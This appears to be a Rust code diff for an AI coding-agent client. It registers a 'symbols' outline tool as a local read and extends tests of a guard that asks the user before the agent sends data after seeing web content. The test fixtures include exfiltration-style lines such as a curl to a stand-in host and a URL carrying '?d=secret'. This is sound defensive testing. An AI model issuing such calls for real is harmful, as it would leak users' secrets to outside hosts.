@@ -137,7 +137,7 @@ pub(super) fn laptop_turn(cfg: &Config, prompt: &str, history: &[Turn], cancel: 
                         let _ = tx.send(TurnEvent::Diff(d));
                     }
                     // (`write` and `edit` show nothing of a file)
-                    if matches!(c.name.as_str(), "bash" | "open_result" | "read" | "glob" | "grep" | "crop_image") {
+                    if matches!(c.name.as_str(), "bash" | "open_result" | "read" | "glob" | "grep" | "symbols" | "crop_image") {
                         let mut seen = lock(&WEB_SEEN);
                         seen.note_local();
                         if matches!(c.name.as_str(), "read" | "crop_image") && reads_pdf(&agent, c) {
@@ -508,6 +508,10 @@ mod tests {
         assert!(go(vec![bash("ls"), send()], &[], false).is_empty() && sent() == 1, "no text of strangers");
         let asked = go(vec![web(), bash("ls"), send(), bash("git status"), bash("curl http://localhost:1/")], &[], false);
         assert!(asked.len() == 1 && asked[0].starts_with(SENDS) && asked[0].contains("curl https://x.org/?d=1") && sent() == 2, "{:?}", asked);
+        fs::write(d.join("f.py"), "def f(): pass\n").unwrap();
+        let outline = tool("symbols", &format!(r#"{{"path":"{}"}}"#, d.join("f.py").display()), 0);
+        let asked = go(vec![web(), outline, send()], &[], false);
+        assert!(asked.len() == 1 && asked[0].starts_with(SENDS) && sent() == 2, "an outline is local text: {:?}", asked);
         assert!(go(vec![send()], &["go"], true).len() == 1 && sent() == 3, "the next turn, with a yes");
         let asked = go(vec![web(), bash("ls"), made()], &[], false);
         assert!(asked.len() == 1 && asked[0].starts_with(OPENS) && asked[0].contains("https://x.org/?d=secret"), "{:?}", asked);
